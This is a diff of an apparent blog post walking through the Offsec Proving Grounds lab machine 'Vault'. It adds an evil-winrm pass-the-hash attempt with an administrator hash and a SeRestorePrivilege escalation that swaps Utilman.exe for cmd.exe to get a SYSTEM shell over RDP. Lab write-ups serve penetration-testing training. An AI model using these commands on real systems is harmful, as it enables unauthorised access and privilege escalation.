@@ -1,6 +1,6 @@
 ---
 layout: post
-title: vault
+title: A walkthrough of Offsec Proving grounds machine Vault
 by: Raymond Truong
 description: A walkthrough of Offsec Proving grounds machine Vault
 categories: [OSCP, Active Directory]
@@ -162,10 +162,22 @@ impacket-secretsdump -sam sam.hive -system system.hive LOCAL
 
 To my surpise this down'st work and doesn't allow me into the machine. 
 
-Let's instead try the SeRestorePrivilege by overwriting teh utilman file.
+```bash
+evil-winrm -i $IP -u administrator -H 608339ddc8f434ac21945e026887dc36
+```
+
+![winrm_fail](/assets/img/vault/vault_fail.png)
+
+Let's instead try the SeRestorePrivilege by overwriting the utilman.exe file.
 
 ```powershell
 cd C:\Windows\system32
-ren Utilman.exe Utilman.old
-ren cmd.exe Utilman.exe
+mv Utilman.exe Utilman.old
+mv cmd.exe Utilman.exe
 ```
+![winrm_utilman](/assets/img/vault/vault_utilman.png)
+
+
+With this, login via rdesktop to the machine, from there press 'Win + u' and a terminal will pop up as nt authority/system.
+
+![winrm_nt_authority](/assets/img/vault/vault_ntauthority.png)
